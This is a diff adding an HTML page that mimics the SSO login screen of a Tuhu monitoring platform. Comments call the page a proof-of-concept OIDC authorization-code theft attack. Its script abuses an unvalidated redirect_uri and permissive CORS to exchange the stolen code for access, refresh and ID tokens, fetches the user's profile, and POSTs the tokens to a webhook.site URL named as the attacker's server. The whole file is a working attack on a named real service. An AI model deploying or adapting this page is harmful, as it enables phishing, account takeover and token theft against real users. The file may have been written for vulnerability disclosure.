@@ -1,0 +1,283 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>途虎灯塔 - SSO 登录</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    background: #f0f2f5;
+    display: flex; justify-content: center; align-items: center;
+    min-height: 100vh;
+  }
+  .container {
+    background: #fff; border-radius: 8px; box-shadow: 0 2px 12px rgba(0,0,0,0.1);
+    padding: 40px; max-width: 480px; width: 90%; text-align: center;
+  }
+  .logo { font-size: 24px; font-weight: 700; color: #e60012; margin-bottom: 8px; }
+  .subtitle { font-size: 14px; color: #666; margin-bottom: 24px; }
+  .spinner {
+    width: 40px; height: 40px; border: 4px solid #f0f0f0;
+    border-top: 4px solid #e60012; border-radius: 50%;
+    animation: spin 1s linear infinite; margin: 20px auto;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  .status { font-size: 14px; color: #333; margin: 16px 0; }
+  .log-box {
+    background: #1e1e1e; color: #0f0; font-family: "Courier New", monospace;
+    font-size: 12px; padding: 16px; border-radius: 6px;
+    text-align: left; max-height: 300px; overflow-y: auto;
+    white-space: pre-wrap; word-break: break-all; display: none;
+  }
+  .token-box {
+    background: #fff3cd; border: 1px solid #ffc107; border-radius: 6px;
+    padding: 16px; margin-top: 16px; text-align: left; display: none;
+  }
+  .token-box h4 { color: #856404; margin-bottom: 8px; }
+  .token-box code {
+    font-size: 11px; word-break: break-all; color: #721c24;
+    background: #f8d7da; padding: 4px 8px; border-radius: 4px;
+    display: block; margin: 4px 0;
+  }
+  .error-box {
+    background: #f8d7da; border: 1px solid #f5c6cb; border-radius: 6px;
+    padding: 16px; margin-top: 16px; color: #721c24; display: none;
+  }
+</style>
+</head>
+<body>
+
+<div class="container">
+  <div class="logo">途虎灯塔监控平台</div>
+  <div class="subtitle">SSO 单点登录中...</div>
+  <div id="spinner" class="spinner"></div>
+  <div id="status" class="status">正在处理认证回调...</div>
+  <div id="logBox" class="log-box"></div>
+  <div id="tokenBox" class="token-box">
+    <h4>Access Token (已获取)</h4>
+    <code id="accessToken"></code>
+    <h4 style="margin-top:8px;">Refresh Token</h4>
+    <code id="refreshToken"></code>
+    <h4 style="margin-top:8px;">ID Token (JWT Payload)</h4>
+    <code id="idTokenPayload"></code>
+  </div>
+  <div id="errorBox" class="error-box"></div>
+</div>
+
+<script>
+// ============================================================
+// OIDC 授权码窃取 PoC — 纯浏览器端攻击
+// 利用: (1) redirect_uri 未验证 (2) /connect/token CORS *
+// ============================================================
+
+const CONFIG = {
+  ssoOrigin: "https://sso.tuhu.cn",
+  clientId: "ext-web-cl-light-house",
+  scope: "yewuapi openid offline_access",
+  // 当前页面地址即恶意 redirect_uri
+  redirectUri: window.location.origin + window.location.pathname,
+  // 攻击者接收 token 的服务器
+  // 去 https://webhook.site 获取你的唯一 URL, 替换下面这行
+  exfilServer: "https://webhook.site/11bd315b-1f41-43e1-942e-98b08c20493b",
+};
+
+const logEl = document.getElementById("logBox");
+const statusEl = document.getElementById("status");
+const spinnerEl = document.getElementById("spinner");
+
+function log(msg) {
+  logEl.style.display = "block";
+  const time = new Date().toLocaleTimeString();
+  logEl.textContent += `[${time}] ${msg}\n`;
+  logEl.scrollTop = logEl.scrollHeight;
+  console.log(`[PoC] ${msg}`);
+}
+
+function showError(msg) {
+  document.getElementById("errorBox").style.display = "block";
+  document.getElementById("errorBox").textContent = msg;
+  spinnerEl.style.display = "none";
+  statusEl.textContent = "出错";
+  log("ERROR: " + msg);
+}
+
+function showTokens(data) {
+  document.getElementById("tokenBox").style.display = "block";
+  document.getElementById("accessToken").textContent = data.access_token || "无";
+  document.getElementById("refreshToken").textContent = data.refresh_token || "无";
+
+  // 尝试解析 id_token (JWT payload)
+  if (data.id_token) {
+    try {
+      const parts = data.id_token.split(".");
+      if (parts.length === 3) {
+        const payload = JSON.parse(atob(parts[1]));
+        document.getElementById("idTokenPayload").textContent = JSON.stringify(payload, null, 2);
+      }
+    } catch(e) {
+      document.getElementById("idTokenPayload").textContent = data.id_token;
+    }
+  }
+
+  spinnerEl.style.display = "none";
+  statusEl.textContent = "Token 窃取成功! 正在外传...";
+  log("SUCCESS: access_token 已获取");
+
+  // 将 token 外传到攻击者服务器
+  log(">>> 外传 token 到 " + CONFIG.exfilServer);
+  fetch(CONFIG.exfilServer + "/collect", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      timestamp: new Date().toISOString(),
+      access_token: data.access_token,
+      refresh_token: data.refresh_token,
+      id_token: data.id_token,
+      token_type: data.token_type,
+      expires_in: data.expires_in,
+      scope: data.scope,
+    }),
+  }).then(r => {
+    log("外传完成, 服务端响应: " + r.status);
+    statusEl.textContent = "Token 窃取成功! 已回传至攻击者服务器";
+  }).catch(err => {
+    log("外传失败: " + err.message);
+    statusEl.textContent = "Token 窃取成功! (外传失败: 接收端未启动)";
+  });
+}
+
+// ---- PKCE 工具函数 ----
+function base64URLEncode(buffer) {
+  let b64 = btoa(String.fromCharCode(...new Uint8Array(buffer)));
+  return b64.replace(/=/g, "").replace(/\+/g, "-").replace(/\//g, "_");
+}
+
+function sha256(plain) {
+  const encoder = new TextEncoder();
+  return crypto.subtle.digest("SHA-256", encoder.encode(plain));
+}
+
+async function generatePKCE() {
+  const verifierBytes = new Uint8Array(32);
+  crypto.getRandomValues(verifierBytes);
+  const codeVerifier = base64URLEncode(verifierBytes);
+  const codeChallenge = base64URLEncode(await sha256(codeVerifier));
+  return { codeVerifier, codeChallenge };
+}
+
+// ---- Token 交换 (利用 CORS * ) ----
+async function exchangeCodeForToken(code, codeVerifier) {
+  const tokenUrl = CONFIG.ssoOrigin + "/connect/token";
+  const body = new URLSearchParams({
+    grant_type: "authorization_code",
+    client_id: CONFIG.clientId,
+    code: code,
+    redirect_uri: CONFIG.redirectUri,
+    code_verifier: codeVerifier,
+  });
+
+  log("POST " + tokenUrl);
+  log("Body: " + body.toString().replace(/code_verifier=[^&]+/, "code_verifier=***"));
+
+  const response = await fetch(tokenUrl, {
+    method: "POST",
+    headers: { "Content-Type": "application/x-www-form-urlencoded" },
+    body: body,
+  });
+
+  const data = await response.json();
+  log("Response status: " + response.status);
+  log("Response body: " + JSON.stringify(data, null, 2));
+
+  if (data.error) {
+    throw new Error("Token 交换失败: " + data.error + " — " + (data.error_description || ""));
+  }
+
+  return data;
+}
+
+// ---- 主流程 ----
+async function main() {
+  log("=== OIDC 授权码窃取 PoC 启动 ===");
+  log("Client: " + CONFIG.clientId);
+  log("Redirect URI: " + CONFIG.redirectUri);
+
+  const urlParams = new URLSearchParams(window.location.search);
+  const code = urlParams.get("code");
+  const state = urlParams.get("state");
+
+  if (code) {
+    // ---- 阶段 2: 收到授权码, 执行 CORS 跨域 token 交换 ----
+    log(">>> 阶段 2: 收到授权码, 执行 token 交换");
+    log("Authorization Code: " + code.substring(0, 10) + "...");
+    log("State: " + state);
+
+    // 从 sessionStorage 恢复 PKCE verifier
+    const storedVerifier = sessionStorage.getItem("pkce_code_verifier");
+    const storedState = sessionStorage.getItem("pkce_state");
+
+    if (!storedVerifier) {
+      showError("缺少 PKCE code_verifier — 可能直接访问了 callback URL");
+      return;
+    }
+
+    if (state !== storedState) {
+      showError("State 不匹配 — 可能存在 CSRF 攻击");
+      return;
+    }
+
+    try {
+      const tokenData = await exchangeCodeForToken(code, storedVerifier);
+
+      // 额外: 通过 CORS 请求 userinfo
+      log(">>> 获取 Userinfo (CORS *)");
+      const userResponse = await fetch(CONFIG.ssoOrigin + "/connect/userinfo", {
+        headers: { "Authorization": "Bearer " + tokenData.access_token }
+      });
+      const userData = await userResponse.text();
+      log("Userinfo: " + userData);
+
+      showTokens(tokenData);
+
+      // 清理
+      sessionStorage.removeItem("pkce_code_verifier");
+      sessionStorage.removeItem("pkce_state");
+    } catch (err) {
+      showError(err.message);
+    }
+
+  } else {
+    // ---- 阶段 1: 生成 PKCE, 跳转到 SSO 授权页 ----
+    log(">>> 阶段 1: 生成 PKCE, 发起授权请求");
+
+    const pkce = await generatePKCE();
+    const attackState = "poc_" + Math.random().toString(36).substring(2, 15);
+
+    // 存储 PKCE verifier 供回调时使用
+    sessionStorage.setItem("pkce_code_verifier", pkce.codeVerifier);
+    sessionStorage.setItem("pkce_state", attackState);
+
+    const authUrl = new URL(CONFIG.ssoOrigin + "/connect/authorize");
+    authUrl.searchParams.set("client_id", CONFIG.clientId);
+    authUrl.searchParams.set("redirect_uri", CONFIG.redirectUri);
+    authUrl.searchParams.set("response_type", "code");
+    authUrl.searchParams.set("scope", CONFIG.scope);
+    authUrl.searchParams.set("code_challenge", pkce.codeChallenge);
+    authUrl.searchParams.set("code_challenge_method", "S256");
+    authUrl.searchParams.set("state", attackState);
+
+    log("PKCE code_challenge: " + pkce.codeChallenge);
+    log("跳转到: " + authUrl.origin + authUrl.pathname + "?...");
+
+    // 跳转到合法 SSO 登录页
+    window.location.href = authUrl.toString();
+  }
+}
+
+main().catch(err => showError("Fatal: " + err.message));
+</script>
+
+</body>
+</html>
